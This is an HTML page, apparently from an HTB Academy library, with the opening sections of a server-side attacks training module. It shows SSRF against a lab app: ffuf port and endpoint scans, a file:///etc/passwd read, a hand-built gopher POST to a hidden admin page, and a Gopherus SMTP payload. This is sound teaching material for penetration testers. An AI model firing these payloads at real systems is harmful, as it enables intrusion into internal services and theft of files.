@@ -1,0 +1,702 @@
+<!doctype html>
+<html lang="id" data-theme="dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="dark light">
+<title>Server-side Attacks · HTB Academy Library</title>
+<meta name="description" content="Server side attacks target the application or service provided by a server, whereas client side attacks occur at the client&#39;s machine, not the server itself. Understanding and identifying the differences is essential…">
+<link rel="icon" href="../../assets/img/favicon.svg" type="image/svg+xml">
+<link rel="preload" href="../../assets/fonts/inter.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="../../assets/fonts/space-grotesk.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../../assets/css/main.css">
+<link rel="stylesheet" href="../../assets/css/components.css">
+<link rel="stylesheet" href="../../assets/css/pages.css">
+<link rel="stylesheet" href="../../assets/css/article.css">
+<link rel="stylesheet" href="../../assets/css/responsive.css">
+<script>
+try{var t=localStorage.getItem('htb-portal-theme');if(t==='light'||t==='dark')document.documentElement.dataset.theme=t}catch(e){}
+</script>
+</head>
+<body class="page-module" data-base="../../" data-page="module">
+<a class="skip-link" href="#main">Lewati ke konten</a>
+<div class="app">
+  <aside class="sidebar" id="sidebar" aria-label="Navigasi utama">
+    <div class="sidebar-inner">
+      <a class="brand" href="../../index.html" aria-label="HTB Academy Library, dashboard">
+        <span class="brand-mark"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3 5 6v5c0 4.4 2.9 8.2 7 10 4.1-1.8 7-5.6 7-10V6z"/><path d="m9 12 2 2 4-4"/></svg><span class="brand-prompt">&gt;_</span></span>
+        <span class="brand-text"><strong>HTB Academy</strong><small>Learning Library</small></span>
+      </a>
+      <nav class="nav-main"><a href="../../index.html"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="7" height="7"/><rect x="14" y="3" width="7" height="7"/><rect x="3" y="14" width="7" height="7"/><rect x="14" y="14" width="7" height="7"/></svg><span>Dashboard</span></a><a href="../../modules/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg><span>Modul</span></a><a href="../../paths/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="6" cy="19" r="2"/><circle cx="18" cy="5" r="2"/><path d="M8 19h5a3 3 0 0 0 3-3V8"/><path d="M6 17V9a4 4 0 0 1 4-4h2"/></svg><span>Learning Path</span></a><a href="../../bookmarks/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg><span>Bookmark</span></a></nav>
+      <div class="side-section">
+        <div class="side-label">Kategori</div>
+        <div class="side-cats"><a class="side-cat" href="../../modules/?category=defensive"><span class="cat-dot cat-defensive"></span>Defensive</a><a class="side-cat" href="../../modules/?category=offensive"><span class="cat-dot cat-offensive"></span>Offensive</a><a class="side-cat" href="../../modules/?category=general"><span class="cat-dot cat-general"></span>General</a><a class="side-cat" href="../../modules/?category=purple"><span class="cat-dot cat-purple"></span>Purple</a></div>
+      </div>
+      <div class="side-section side-paths">
+        <div class="side-label">Learning path</div>
+        <a class="side-link" href="../../paths/">Lihat semua path <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></a>
+      </div>
+      <div class="sidebar-foot">
+        <div class="side-actions">
+          <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+          <span class="local-badge"><span class="dot"></span> Bookmark tersimpan lokal</span>
+        </div>
+      </div>
+    </div>
+  </aside>
+  <div class="app-main">
+    <header class="topbar">
+      <button class="icon-btn menu-btn" type="button" data-menu-toggle aria-label="Buka navigasi" aria-controls="sidebar" aria-expanded="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 7h16"/><path d="M4 12h16"/><path d="M4 17h16"/></svg></button>
+      <div class="topbar-title">Server-side Attacks</div>
+      <button class="search-trigger" type="button" data-search-open aria-label="Cari modul dan materi">
+        <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><span>Cari modul atau materi…</span><kbd>Ctrl K</kbd>
+      </button>
+      <div class="topbar-right">
+        <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+      </div>
+    </header>
+    <main id="main" class="main">
+<nav class="breadcrumb"><a href="../../index.html">Dashboard</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/">Modul</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/?category=offensive">Offensive</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><span>Server-side Attacks</span></nav>
+
+<header class="module-hero">
+  <div class="module-hero-main">
+    <div class="module-badges"><a class="badge cat-path" href="../../modules/?path=web-penetration-tester">Web Penetration Tester</a><a class="badge cat-offensive" href="../../modules/?category=offensive">Offensive</a></div>
+    <h1>Server-side Attacks</h1>
+    <p class="module-summary">Server side attacks target the application or service provided by a server, whereas client side attacks occur at the client&#39;s machine, not the server itself. Understanding and identifying the differences is essential…</p>
+    <div class="module-meta">
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m12 2 9 5-9 5-9-5z"/><path d="m3 12 9 5 9-5"/><path d="m3 17 9 5 9-5"/></svg>19 bagian</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>±33 menit</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="18" height="18" rx="2"/><circle cx="8.5" cy="8.5" r="1.5"/><path d="m21 15-5-5L5 21"/></svg>39 gambar</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg>7.245 kata</span>
+    </div>
+    <div class="module-actions">
+      <button class="btn btn-primary" type="button" data-bookmark="server-side-attacks" aria-pressed="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> <span>Bookmark</span></button>
+      <a class="btn btn-ghost" href="../../downloads/server-side-attacks.md" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh .md</a>
+      <button class="btn btn-ghost" type="button" data-print><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 9V3h12v6"/><rect x="4" y="9" width="16" height="8" rx="2"/><path d="M6 17h12v4H6z"/></svg> Cetak</button>
+    </div>
+  </div>
+</header>
+
+<div class="reading-layout">
+  <article class="article" id="article">
+    <section class="lesson" id="section-1" data-section="1"><div class="lesson-kicker">Bagian 01</div><h1>Introduction to Server-side Attacks<a class="anchor" href="#section-1" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Server-side attacks target the application or service provided by a server, whereas client-side attacks occur at the client's machine, not the server itself. Understanding and identifying the differences is essential for penetration testing and bug bounty hunting.</p>
+<p>For instance, vulnerabilities like Cross-Site Scripting (XSS) target the web browser, i.e., the client. On the other hand, server-side attacks target the web server. In this module, we will discuss four classes of server-side vulnerabilities:</p>
+<ul>
+<li>Server-Side Request Forgery (SSRF)</li>
+<li>Server-Side Template Injection (SSTI)</li>
+<li>Server-Side Includes (SSI) Injection</li>
+<li>eXtensible Stylesheet Language Transformations (XSLT) Server-Side Injection</li>
+</ul>
+<hr>
+<h2 id="section-1-h2-1" class="anchored">Server-Side Request Forgery (SSRF)</h2>
+<p><a href="https://owasp.org/www-community/attacks/Server_Side_Request_Forgery" target="_blank" rel="noopener noreferrer">Server-Side Request Forgery (SSRF)</a> is a vulnerability that allows an attacker to manipulate a web application into sending unauthorized requests from the server.&nbsp;This vulnerability&nbsp;often occurs when an application makes HTTP requests to other servers based on user input. Successful exploitation of SSRF can enable an attacker to access internal systems, bypass firewalls, and retrieve sensitive information.</p>
+<hr>
+<h2 id="section-1-h2-2" class="anchored">Server-Side Template Injection (SSTI)</h2>
+<p>Web applications can utilize templating engines and server-side templates to generate responses, such as HTML content dynamically.&nbsp;This&nbsp;generation is often based on user input, enabling the web application to respond to user input dynamically. When an attacker can inject template code, a <a href="https://owasp.org/www-project-web-security-testing-guide/v41/4-Web_Application_Security_Testing/07-Input_Validation_Testing/18-Testing_for_Server_Side_Template_Injection" target="_blank" rel="noopener noreferrer">Server-Side Template Injection</a> vulnerability can occur. SSTI can lead to various security risks, including data leakage and even full server compromise via remote code execution.</p>
+<hr>
+<h2 id="section-1-h2-3" class="anchored">Server-Side Includes (SSI) Injection</h2>
+<p>Similar to server-side templates, server-side includes (SSI) can be used to generate HTML responses dynamically. SSI directives instruct the web server to include additional content dynamically. These directives are embedded in HTML files. For instance, SSI can be used to include content that is present in all HTML pages, such as headers or footers. When an attacker can inject commands into the SSI directives, <a href="https://owasp.org/www-community/attacks/Server-Side_Includes_(SSI)_Injection" target="_blank" rel="noopener noreferrer">Server-Side Includes (SSI) Injection</a> can occur. SSI injection can lead to data leakage or even remote code execution.</p>
+<hr>
+<h2 id="section-1-h2-4" class="anchored">XSLT Server-Side Injection</h2>
+<p>XSLT (Extensible Stylesheet Language Transformations) server-side injection is a vulnerability that arises when an attacker can manipulate XSLT transformations performed on the server. XSLT is a language used to transform XML documents into other formats, such as HTML, and is commonly employed in web applications to generate content dynamically. In the context of XSLT server-side injection, attackers exploit weaknesses in how XSLT transformations are handled, allowing them to inject and execute arbitrary code on the server.</p>
+</div></section>
+<section class="lesson" id="section-2" data-section="2"><div class="lesson-kicker">Bagian 02</div><h1>Introduction to SSRF<a class="anchor" href="#section-2" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p><a href="https://owasp.org/Top10/A10_2021-Server-Side_Request_Forgery_%28SSRF%29/" target="_blank" rel="noopener noreferrer">SSRF</a> vulnerabilities are part of OWASP's Top 10. This type of vulnerability occurs when a web application fetches additional resources from a remote location based on user-supplied data, such as a URL.</p>
+<hr>
+<h2 id="section-2-h2-1" class="anchored">Server-side Request Forgery</h2>
+<p>Suppose a web server fetches remote resources based on user input. In that case, an attacker might be able to coerce the server into making requests to arbitrary URLs supplied by the attacker, i.e., the web server is vulnerable to SSRF. While this might not sound particularly bad at first, depending on the web application's configuration, SSRF vulnerabilities can have devastating consequences, as we will see in the upcoming sections.</p>
+<p>Furthermore, if the web application relies on a user-supplied URL scheme or protocol, an attacker might be able to cause even further undesired behavior by manipulating the URL scheme. For instance, the following URL schemes are commonly used in the exploitation of SSRF vulnerabilities:</p>
+<ul>
+<li><code>http://</code> and <code>https://</code>: These URL schemes fetch content via HTTP/S requests. An attacker might use this in the exploitation of SSRF vulnerabilities to bypass WAFs, access restricted endpoints, or access endpoints in the internal network</li>
+<li><code>file://</code>: This URL scheme reads a file from the local file system. An attacker might use this in the exploitation of SSRF vulnerabilities to read local files on the web server (LFI)</li>
+<li><code>gopher://</code>: This protocol can send arbitrary bytes to the specified address. An attacker might use this in the exploitation of SSRF vulnerabilities to send HTTP POST requests with arbitrary payloads or communicate with other services, such as SMTP servers or databases</li>
+</ul>
+<p>For more details on advanced SSRF exploitation techniques, such as filter bypasses and DNS rebinding, check out the <a href="https://academy.hackthebox.com/module/details/231" target="_blank" rel="noopener noreferrer">Modern Web Exploitation Techniques</a> module.</p>
+</div></section>
+<section class="lesson" id="section-3" data-section="3"><div class="lesson-kicker">Bagian 03</div><h1>Identifying SSRF<a class="anchor" href="#section-3" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>After discussing the basics of SSRF vulnerabilities, let us jump right into an example web application.</p>
+<hr>
+<h2 id="section-3-h2-1" class="anchored">Confirming SSRF</h2>
+<p>Looking at the web application, we are greeted with some generic text as well as functionality to schedule appointments:</p>
+<p><img class="md-image" src="../../assets/media/ef/ef5458b3f76436df.webp" alt="Text about DefendTech Innovations' commitment to client relationships and security, with a 'Schedule an appointment' section featuring a date picker and 'Check Availability' button." width="1128" height="487" loading="lazy" decoding="async" data-full="../../assets/media/ef/ef5458b3f76436df.webp" data-caption="Text about DefendTech Innovations' commitment to client relationships and security, with a 'Schedule an appointment' section featuring a date picker and 'Check Availability' button."></p>
+<p>After checking the availability of a date, we can observe the following request in Burp:</p>
+<p><img class="md-image" src="../../assets/media/89/8979dd17889a6531.webp" alt="HTTP POST request to /index.php with date parameter; response indicates availability." width="1552" height="264" loading="lazy" decoding="async" data-full="../../assets/media/89/8979dd17889a6531.webp" data-caption="HTTP POST request to /index.php with date parameter; response indicates availability."></p>
+<p>As we can see, the request contains our chosen date and a URL in the parameter <code>dateserver</code>, which&nbsp;indicates that the web server retrieves the availability information from a separate system, as specified by the URL passed in this POST parameter.</p>
+<p>To confirm an SSRF vulnerability, let us supply a URL pointing to our system to the web application:</p>
+<p><img class="md-image" src="../../assets/media/21/21377ab4332d30ec.webp" alt="HTTP POST request to /index.php with date parameter to 172.17.0.1:8000/ssrf." width="1553" height="220" loading="lazy" decoding="async" data-full="../../assets/media/21/21377ab4332d30ec.webp" data-caption="HTTP POST request to /index.php with date parameter to 172.17.0.1:8000/ssrf."></p>
+<p>In a <code>netcat</code> listener, we can receive a connection, thus confirming SSRF:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">nc -lnvp 8000
+
+listening on [any] 8000 ...
+connect to [172.17.0.1] from (UNKNOWN) [172.17.0.2] 38782
+GET /ssrf HTTP/1.1
+Host: 172.17.0.1:8000
+Accept: */*
+</code></pre></div><p>To determine whether the HTTP response reflects the SSRF response to us, let us point the web application to itself by providing the URL <code>http://127.0.0.1/index.php</code>:</p>
+<p><img class="md-image" src="../../assets/media/06/064cbed6ae57ac28.webp" alt="HTTP POST request to /index.php with date parameter; response includes DefendTech Innovations title." width="1547" height="344" loading="lazy" decoding="async" data-full="../../assets/media/06/064cbed6ae57ac28.webp" data-caption="HTTP POST request to /index.php with date parameter; response includes DefendTech Innovations title."></p>
+<p>Since the response contains the web application's HTML code, the SSRF vulnerability is not blind, i.e., the response is displayed to us.</p>
+<hr>
+<h2 id="section-3-h2-2" class="anchored">Enumerating the System</h2>
+<p>We can utilize the SSRF vulnerability to conduct a port scan of the system and enumerate the running services. To achieve this, we need to be able to infer whether a port is open or not from the response to our SSRF payload. If we supply a port that we assume is closed (such as <code>81</code>), the response contains an error message:</p>
+<p><img class="md-image" src="../../assets/media/96/9600cac41343797b.webp" alt="HTTP POST request to /index.php with date parameter; response shows connection error to 127.0.0.1 port 81." width="1552" height="263" loading="lazy" decoding="async" data-full="../../assets/media/96/9600cac41343797b.webp" data-caption="HTTP POST request to /index.php with date parameter; response shows connection error to 127.0.0.1 port 81."></p>
+<p>This&nbsp;enables us to conduct an internal port scan of the web server through the SSRF vulnerability. We can do this using a fuzzer like <code>ffuf</code>. Let us first create a wordlist of the ports we want to scan. In this case, we'll use the first 10,000 ports:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">seq 1 10000 &gt; ports.txt
+</code></pre></div><p>Afterward, we can fuzz all open ports by filtering out responses that contain the error message we identified earlier.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">[!bash!]$&nbsp;ffuf&nbsp;-w ./ports.txt -u http://172.17.0.2/index.php -X POST -H "Content-Type: application/x-www-form-urlencoded" -d "dateserver=http://127.0.0.1:FUZZ/&amp;date=2024-01-01" -fr "Failed to connect to"
+
+&lt;SNIP&gt;
+
+[Status: 200, Size: 45, Words: 7, Lines: 1, Duration: 0ms]
+&nbsp; &nbsp;&nbsp;* FUZZ: 3306
+[Status: 200, Size: 8285, Words: 2151, Lines: 158, Duration: 338ms]
+&nbsp; &nbsp;&nbsp;* FUZZ: 80
+</code></pre></div><p>The results show that the web server runs a service on port <code>3306</code>, typically used for a SQL database. If the web server ran other internal services, such as internal web applications, we could also identify and access them through the SSRF vulnerability.</p>
+</div></section>
+<section class="lesson" id="section-4" data-section="4"><div class="lesson-kicker">Bagian 04</div><h1>Exploiting SSRF<a class="anchor" href="#section-4" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>After discussing how to identify SSRF vulnerabilities and utilize them to enumerate the web server, let us explore further exploitation techniques to increase the impact of SSRF vulnerabilities.</p>
+<hr>
+<h2 id="section-4-h2-1" class="anchored">Accessing Restricted Endpoints</h2>
+<p>As we have seen, the web application fetches availability information from the URL <code>dateserver.htb</code>. However, when we add this domain to our hosts file and attempt to access it, we are unable to do so:</p>
+<p><img class="md-image" src="../../assets/media/bc/bc4c37c3aa049f2a.webp" alt="Forbidden access message: You don't have permission to access this resource. Apache server at dateserver.htb." width="1141" height="235" loading="lazy" decoding="async" data-full="../../assets/media/bc/bc4c37c3aa049f2a.webp" data-caption="Forbidden access message: You don't have permission to access this resource. Apache server at dateserver.htb."></p>
+<p>However, we can access and enumerate the domain through the SSRF vulnerability. For instance, we can conduct a directory brute-force attack to enumerate additional endpoints using <code>ffuf</code>. To do so, let us first determine the web server's response when we access a non-existent page:</p>
+<p><img class="md-image" src="../../assets/media/07/0701b566803697f9.webp" alt="HTTP POST request to /index.php with date parameter; response shows 404 Not Found error." width="1548" height="343" loading="lazy" decoding="async" data-full="../../assets/media/07/0701b566803697f9.webp" data-caption="HTTP POST request to /index.php with date parameter; response shows 404 Not Found error."></p>
+<p>As we can see, the web server responds with the default Apache 404 response. To also filter out any HTTP 403 responses, we will filter our results based on the string <code>Server at dateserver.htb Port 80</code>, which is contained in the default Apache error pages. Since the web application runs PHP, we will specify the <code>.php</code> extension:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">ffuf -w /opt/SecLists/Discovery/Web-Content/raft-small-words.txt -u http://172.17.0.2/index.php -X POST -H "Content-Type: application/x-www-form-urlencoded" -d "dateserver=http://dateserver.htb/FUZZ.php&amp;date=2024-01-01" -fr "Server at dateserver.htb Port 80"
+
+&lt;SNIP&gt;
+
+[Status: 200, Size: 361, Words: 55, Lines: 16, Duration: 3872ms]
+&nbsp; &nbsp;&nbsp;* FUZZ: admin
+[Status: 200, Size: 11, Words: 1, Lines: 1, Duration: 6ms]
+&nbsp; &nbsp;&nbsp;* FUZZ: availability
+</code></pre></div><p>We have successfully identified an additional internal endpoint that we can now access through the SSRF vulnerability by specifying the URL <code>http://dateserver.htb/admin.php</code> in the <code>dateserver</code> POST parameter, potentially allowing us to access sensitive admin information.</p>
+<hr>
+<h2 id="section-4-h2-2" class="anchored">Local File Inclusion (LFI)</h2>
+<p>As seen a few sections ago, we can manipulate the URL scheme to provoke further unexpected behavior. Since the URL scheme is part of the URL supplied to the web application, let us attempt to read local files from the file system using the <code>file://</code> URL scheme. We can achieve this by supplying the URL <code>file:///etc/passwd</code>.</p>
+<p><img class="md-image" src="../../assets/media/05/05be45ab3fcd4070.webp" alt="HTTP POST request to /index.php with date parameter; response shows contents of /etc/passwd file." width="1550" height="570" loading="lazy" decoding="async" data-full="../../assets/media/05/05be45ab3fcd4070.webp" data-caption="HTTP POST request to /index.php with date parameter; response shows contents of /etc/passwd file."></p>
+<p>We can use this to read arbitrary files on the filesystem, including the web application's source code. For more details about exploiting LFI vulnerabilities, check out the <a href="https://academy.hackthebox.com/module/details/23" target="_blank" rel="noopener noreferrer">File Inclusion</a> module.</p>
+<hr>
+<h2 id="section-4-h2-3" class="anchored">The gopher Protocol</h2>
+<p>As we have seen previously, we can use SSRF to access restricted internal endpoints. However, we are restricted to GET requests as there is no way to send a POST request with the <code>http://</code> URL scheme. For instance, let us consider a different version of the previous web application. Assuming we identified the internal endpoint <code>/admin.php</code> just like before, however, this time the response looks like this:</p>
+<p><img class="md-image" src="../../assets/media/27/27f4ed770b739274.webp" alt="HTTP POST request to /index.php with date parameter; response shows Admin Dashboard login form." width="1545" height="611" loading="lazy" decoding="async" data-full="../../assets/media/27/27f4ed770b739274.webp" data-caption="HTTP POST request to /index.php with date parameter; response shows Admin Dashboard login form."></p>
+<p>As we can see, the admin endpoint is protected by a login prompt. From the HTML form, we can deduce that we need to send a POST request to <code>/admin.php</code> containing the password in the <code>adminpw</code> POST parameter. However, there is no way to send this POST request using the <code>http://</code> URL scheme.</p>
+<p>Instead, we can use the <a href="https://datatracker.ietf.org/doc/html/rfc1436" target="_blank" rel="noopener noreferrer">gopher</a> URL scheme to send arbitrary bytes to a TCP socket. This protocol enables us to create a POST request by building the HTTP request ourselves.</p>
+<p>Assuming we want to try common weak passwords, such as <code>admin</code>, we can send the following POST request:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">POST</span> <span class="hljs-string">/admin.php</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>dateserver.htb
+<span class="hljs-attribute">Content-Length</span><span class="hljs-punctuation">: </span>13
+<span class="hljs-attribute">Content-Type</span><span class="hljs-punctuation">: </span>application/x-www-form-urlencoded
+
+<span class="language-abnf"><span class="hljs-attribute">adminpw</span><span class="hljs-operator">=</span>admin
+</span></code></pre></div><p>We need to URL-encode all special characters to construct a valid gopher URL from this. In particular, spaces (<code>%20</code>) and newlines (<code>%0D%0A</code>) must be URL-encoded. Afterward, we need to prefix the data with the gopher URL scheme, the target host and port, and an underscore, resulting in the following gopher URL:</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text"><span class="hljs-attribute">gopher</span>://dateserver.htb:<span class="hljs-number">80</span>/_POST%<span class="hljs-number">20</span>/admin.php%<span class="hljs-number">20</span>HTTP%<span class="hljs-number">2</span>F1.<span class="hljs-number">1</span>%<span class="hljs-number">0</span>D%<span class="hljs-number">0</span>AHost:%<span class="hljs-number">20</span>dateserver.htb%<span class="hljs-number">0</span>D%<span class="hljs-number">0</span>AContent-Length:%<span class="hljs-number">2013</span>%<span class="hljs-number">0</span>D%<span class="hljs-number">0</span>AContent-Type:%<span class="hljs-number">20</span>application/x-www-form-urlencoded%<span class="hljs-number">0</span>D%<span class="hljs-number">0</span>A%<span class="hljs-number">0</span>D%<span class="hljs-number">0</span>Aadminpw%<span class="hljs-number">3</span>Dadmin
+</code></pre></div><p>Our specified bytes are sent to the target when the web application processes this URL. Since we carefully chose the bytes to represent a valid POST request, the internal web server accepts our POST request and responds accordingly. However, since we are sending our URL within the HTTP POST parameter <code>dateserver</code>, which itself is URL-encoded, we need to URL-encode the entire URL again to ensure the correct format of the URL after the web server accepts it. Otherwise, we will get a <code>Malformed URL</code> error. After URL encoding the entire gopher URL one more time, we can finally send the following request:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">POST</span> <span class="hljs-string">/index.php</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>172.17.0.2
+<span class="hljs-attribute">Content-Length</span><span class="hljs-punctuation">: </span>265
+<span class="hljs-attribute">Content-Type</span><span class="hljs-punctuation">: </span>application/x-www-form-urlencoded
+
+<span class="language-apache"><span class="hljs-attribute">dateserver</span>=gopher%<span class="hljs-number">3</span>a//dateserver.htb%<span class="hljs-number">3</span>a80/_POST%<span class="hljs-number">2520</span>/admin.php%<span class="hljs-number">2520</span>HTTP%<span class="hljs-number">252</span>F1.<span class="hljs-number">1</span>%<span class="hljs-number">250</span>D%<span class="hljs-number">250</span>AHost%<span class="hljs-number">3</span>a%<span class="hljs-number">2520</span>dateserver.htb%<span class="hljs-number">250</span>D%<span class="hljs-number">250</span>AContent-Length%<span class="hljs-number">3</span>a%<span class="hljs-number">252013</span>%<span class="hljs-number">250</span>D%<span class="hljs-number">250</span>AContent-Type%<span class="hljs-number">3</span>a%<span class="hljs-number">2520</span>application/x-www-form-urlencoded%<span class="hljs-number">250</span>D%<span class="hljs-number">250</span>A%<span class="hljs-number">250</span>D%<span class="hljs-number">250</span>Aadminpw%<span class="hljs-number">253</span>Dadmin&amp;date=<span class="hljs-number">2024</span>-<span class="hljs-number">01</span>-<span class="hljs-number">01</span>
+</span></code></pre></div><p>As we can see, the internal admin endpoint accepts our provided password, and we can access the admin dashboard:</p>
+<p><img class="md-image" src="../../assets/media/0e/0eb7aa996f948911.webp" alt="HTTP POST request to /index.php with encoded admin.php data; response shows Admin Dashboard with login prompt." width="1541" height="493" loading="lazy" decoding="async" data-full="../../assets/media/0e/0eb7aa996f948911.webp" data-caption="HTTP POST request to /index.php with encoded admin.php data; response shows Admin Dashboard with login prompt."></p>
+<p>We can use the <code>gopher</code> protocol to interact with many internal services, not just HTTP servers. Imagine a scenario where we identify, through an SSRF vulnerability, that TCP port 25 is open on the local system. This is the standard port for SMTP servers. We can also use Gopher to interact with this internal SMTP server. However, constructing syntactically and semantically correct gopher URLs can be time-consuming and effort-intensive. Thus, we will utilize the tool <a href="https://github.com/tarunkant/Gopherus" target="_blank" rel="noopener noreferrer">Gopherus</a> to generate gopher URLs for us. The following services are supported:</p>
+<ul>
+<li>MySQL</li>
+<li>PostgreSQL</li>
+<li>FastCGI</li>
+<li>Redis</li>
+<li>SMTP</li>
+<li>Zabbix</li>
+<li>pymemcache</li>
+<li>rbmemcache</li>
+<li>phpmemcache</li>
+<li>dmpmemcache</li>
+</ul>
+<p>To run the tool, a valid Python 2 installation is required. Afterward, we can run the tool by executing the Python script downloaded from the GitHub repository:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python2.7 gopherus.py
+
+  ________              .__
+ /  _____/  ____ ______ |  |__   ___________ __ __  ______
+/   \  ___ /  _ \\____ \|  |  \_/ __ \_  __ \  |  \/  ___/
+\    \_\  (  &lt;_&gt; )  |_&gt; &gt;   Y  \  ___/|  | \/  |  /\___ \
+ \______  /\____/|   __/|___|  /\___  &gt;__|  |____//____  &gt;
+        \/       |__|        \/     \/                 \/
+
+                author: $_SpyD3r_$
+
+usage: gopherus.py [-h] [--exploit EXPLOIT]
+
+optional arguments:
+  -h, --help         show this help message and exit
+  --exploit EXPLOIT  mysql, postgresql, fastcgi, redis, smtp, zabbix,
+                     pymemcache, rbmemcache, phpmemcache, dmpmemcache
+</code></pre></div><p>Let us generate a valid SMTP URL by supplying the corresponding argument. The tool asks us to input details about the email we intend to send. Afterward, we are given a valid gopher URL that we can use in our SSRF exploitation:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python2.7 gopherus.py --exploit smtp
+
+  ________              .__
+ /  _____/  ____ ______ |  |__   ___________ __ __  ______
+/   \  ___ /  _ \\____ \|  |  \_/ __ \_  __ \  |  \/  ___/
+\    \_\  (  &lt;_&gt; )  |_&gt; &gt;   Y  \  ___/|  | \/  |  /\___ \
+ \______  /\____/|   __/|___|  /\___  &gt;__|  |____//____  &gt;
+        \/       |__|        \/     \/                 \/
+
+                author: $_SpyD3r_$
+
+
+Give Details to send mail: 
+
+Mail from :  attacker@academy.htb
+Mail To :  victim@academy.htb
+Subject :  HelloWorld
+Message :  Hello from SSRF!
+
+Your gopher link is ready to send Mail: 
+
+gopher://127.0.0.1:25/_MAIL%20FROM:attacker%40academy.htb%0ARCPT%20To:victim%40academy.htb%0ADATA%0AFrom:attacker%40academy.htb%0ASubject:HelloWorld%0AMessage:Hello%20from%20SSRF%21%0A.
+
